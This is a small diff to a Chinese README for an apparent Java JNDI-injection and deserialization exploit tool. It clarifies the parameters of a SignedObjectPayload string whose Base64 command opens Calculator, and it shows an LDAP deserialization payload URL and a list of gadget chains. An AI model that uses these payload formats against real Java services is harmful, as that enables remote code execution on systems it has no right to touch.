@@ -351,7 +351,7 @@ ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/[base64_encoded_all:
 * `cc`,`cc4`,`cb`,`hibernate`,`rome`,`rhino`,`spring`
 
 * 利用方式：
-* SignedObjectPayload -> 'CC:cc6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000' 最后两个参数是反序列化的类型
+* SignedObjectPayload -> 'CC:cc6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000' 最后2个类型是脏数据类型和长度，为0则不混淆
 
 + JNDI-Injection-Exploit 用法：
 ```
